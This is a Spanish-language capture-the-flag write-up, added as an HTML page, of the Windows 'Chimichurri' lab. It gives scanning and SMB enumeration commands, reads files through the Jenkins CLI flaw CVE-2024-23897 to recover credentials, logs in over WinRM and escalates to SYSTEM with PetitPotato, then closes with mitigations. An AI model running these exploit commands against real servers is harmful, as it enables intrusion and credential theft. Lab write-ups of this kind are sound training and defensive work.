@@ -1,0 +1,55 @@
+<!doctype html>
+<html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="Chimichurri en The Hackers Labs: enumeración de Active Directory, lectura arbitraria en Jenkins CVE-2024-23897, acceso WinRM y escalada con PetitPotato."><title>Chimichurri | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head>
+<body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header>
+<main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · WINDOWS · PAN COMIDO</p><h1>Chimichurri — De Jenkins a SYSTEM en un controlador de dominio</h1>
+<p>Laboratorio Windows Server 2016 en el que una pista expuesta por SMB condujo a una vulnerabilidad de lectura de archivos en Jenkins. La información recuperada permitió acceder por WinRM y aprovechar <code>SeImpersonatePrivilege</code> mediante PetitPotato para ejecutar procesos como <code>NT AUTHORITY\SYSTEM</code>. Se omiten contraseñas y flags.</p>
+<h2>1. Reconocimiento y superficie de ataque</h2>
+<p>El escaneo identificó servicios característicos de Active Directory: DNS (53), Kerberos (88), LDAP (389/636), SMB (139/445), catálogo global (3268/3269), WinRM (5985) y servicios RPC, además de Jenkins sobre HTTP en el puerto <code>6969</code>. El dominio anunciado fue <code>chimichurri.thl</code>. La presencia de estos puertos orientó la enumeración, pero el rol de controlador de dominio se confirmó posteriormente mediante <code>ProductType=LanmanNT</code>.</p>
+<pre><code>nmap -p- --open -sS -n -Pn &lt;IP_LAB&gt; -oN allPorts
+nmap -sCV -p53,88,135,139,389,445,5985,6969 &lt;IP_LAB&gt; -oN targeted
+curl -s http://&lt;IP_LAB&gt;:6969/api/json | python3 -m json.tool</code></pre>
+<h2>2. Enumeración SMB y pista inicial</h2>
+<p>La enumeración SMB reveló los recursos <code>ADMIN$</code>, <code>C$</code>, <code>IPC$</code>, <code>NETLOGON</code>, <code>SYSVOL</code> y <code>drogas</code>. Este último permitía consultar un archivo de texto sin credenciales. Su contenido remitía al usuario <code>hacker</code>, su escritorio y un archivo llamado <code>perico</code>.</p>
+<pre><code>smbclient -L //&lt;IP_LAB&gt; -N
+smbclient //&lt;IP_LAB&gt;/drogas -N
+# En smbclient: ls; get credenciales.txt</code></pre>
+<p>La pista no era una contraseña en sí misma: indicaba dónde buscar. La exposición de información mediante recursos compartidos redujo drásticamente el espacio de búsqueda.</p>
+<h2>3. Jenkins CLI: CVE-2024-23897</h2>
+<p>La instancia Jenkins (versión identificada: <code>2.361.4</code>) era vulnerable a <strong>CVE-2024-23897</strong>, relacionada con el procesamiento de argumentos de Jenkins CLI. En determinadas condiciones, un argumento con prefijo <code>@</code> permite leer archivos locales del servidor y reflejar líneas en los mensajes de error.</p>
+<pre><code>java -jar jenkins-cli.jar -s http://&lt;IP_LAB&gt;:6969/ -http connect-node '@C:\Users\hacker\Desktop\perico.txt'</code></pre>
+<p>La lectura de <code>perico.txt</code> reveló credenciales de la cuenta <code>hacker</code> (omitidas en esta publicación). Se examinaron además archivos de configuración de Jenkins y se identificó un hash bcrypt de una cuenta de la aplicación; esa investigación no fue necesaria para obtener acceso al sistema.</p>
+<p><strong>Clave técnica:</strong> el fallo permitió lectura arbitraria de archivos, no ejecución remota directa. La progresión ocurrió porque la información expuesta contenía credenciales reutilizables.</p>
+<h2>4. Acceso inicial mediante WinRM</h2>
+<p>Las credenciales recuperadas se validaron por SMB y permitieron iniciar una sesión PowerShell remota mediante Evil-WinRM. La cuenta <code>hacker</code> pertenecía a grupos de usuarios y administración remota, pero no al grupo de administradores del dominio.</p>
+<pre><code>nxc smb &lt;IP_LAB&gt; -d chimichurri.thl -u hacker -p '&lt;PASSWORD&gt;'
+evil-winrm -i &lt;IP_LAB&gt; -u hacker -p '&lt;PASSWORD&gt;'
+whoami /groups
+whoami /priv</code></pre>
+<p>La enumeración de privilegios mostró <code>SeImpersonatePrivilege</code> habilitado. Este derecho no convierte al usuario en administrador: permite suplantar determinados tokens cuando se cumplen las condiciones necesarias.</p>
+<h2>5. Confirmación del rol del servidor</h2>
+<pre><code>Get-ItemProperty 'HKLM:\SYSTEM\CurrentControlSet\Control\ProductOptions' | Select-Object ProductType
+# ProductType: LanmanNT</code></pre>
+<p><code>LanmanNT</code> confirmó que la máquina era un controlador de dominio. También se verificó que el sistema y el proceso PowerShell eran x64. La consulta de usuarios de dominio identificó, entre otras, las cuentas <code>Administrador</code>, <code>hacker</code> y <code>krbtgt</code>.</p>
+<h2>6. Escalada local: de SeImpersonatePrivilege a SYSTEM</h2>
+<p>Se investigó primero PrintSpoofer, pero la compilación probada no llegó a iniciarse: devolvía <code>0xC0000135 (STATUS_DLL_NOT_FOUND)</code>. El análisis de importaciones mostró una dependencia de <code>VCRUNTIME140.dll</code>, ausente en la instalación. Este error era de carga del ejecutable; no demostraba que la técnica de suplantación fuera inviable.</p>
+<p>Se utilizó entonces <strong>PetitPotato</strong>, que aprovechó una interacción RPC relacionada con EFS y una tubería con nombre para provocar la autenticación de un contexto privilegiado. La herramienta suplantó el token, lo duplicó y creó un proceso nuevo con esa identidad.</p>
+<pre><code># Desde una sesión Evil-WinRM del laboratorio
+upload PetitPotato.exe C:\Windows\Temp\PetitPotato.exe
+C:\Windows\Temp\PetitPotato.exe 3 whoami</code></pre>
+<pre><code>[+] ImpersonateNamedPipeClient OK.
+[+] OpenThreadToken OK.
+[+] DuplicateTokenEx OK.
+[+] CreateProcessAsUser OK.
+nt authority\system</code></pre>
+<p>Se confirmó ejecución como <code>NT AUTHORITY\SYSTEM</code>. La sesión Evil-WinRM original continuó siendo <code>hacker</code>; el privilegio elevado correspondía al proceso creado por PetitPotato.</p>
+<h2>7. Permisos NTFS y comprobación de objetivos</h2>
+<p>Los archivos de comprobación del laboratorio estaban en los escritorios de <code>hacker</code> y <code>Administrador</code>. A pesar de conseguir SYSTEM, la lectura directa devolvía acceso denegado. La consulta de ACL reveló que ambos archivos concedían <code>(RX)</code> únicamente a <code>CHIMICHURRI0\Administrador</code>.</p>
+<pre><code>C:\Windows\Temp\PetitPotato.exe 3 "cmd.exe /c icacls C:\Users\hacker\Desktop\user.txt"
+C:\Windows\Temp\PetitPotato.exe 3 "cmd.exe /c icacls C:\Users\Administrador\Desktop\root.txt"
+# Ambos: CHIMICHURRI0\Administrador:(RX)</code></pre>
+<p>La práctica requirió gestionar permisos de lectura en el entorno autorizado para completar la verificación. Esto ilustra la diferencia entre <strong>identidad</strong>, <strong>propiedad del archivo</strong> y <strong>permisos efectivos de una DACL</strong>. Las flags no se publican.</p>
+<h2>8. Impacto y mitigaciones</h2>
+<p>La cadena combinó exposición de información SMB, lectura arbitraria de archivos en Jenkins, credenciales reutilizables, acceso remoto WinRM y una posibilidad de suplantación de tokens en Windows. En un controlador de dominio, el impacto potencial de ejecución como SYSTEM es especialmente grave.</p>
+<p>Las medidas recomendadas incluyen actualizar Jenkins a una versión corregida, restringir acceso a su CLI, eliminar secretos de archivos compartidos y escritorios, rotar credenciales expuestas, limitar WinRM y revisar privilegios de suplantación y superficies RPC. Conviene monitorizar procesos privilegiados inesperados, conexiones RPC anómalas y cambios de permisos NTFS.</p>
+<h2>Conclusión</h2><p>Chimichurri enseña que una vulnerabilidad de lectura aparentemente limitada puede desencadenar el compromiso completo del sistema si revela credenciales. También demuestra que tener un proceso SYSTEM no garantiza leer cualquier archivo por su vía de acceso normal: las ACL siguen importando. <strong>Estado: laboratorio completado.</strong></p>
+</main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
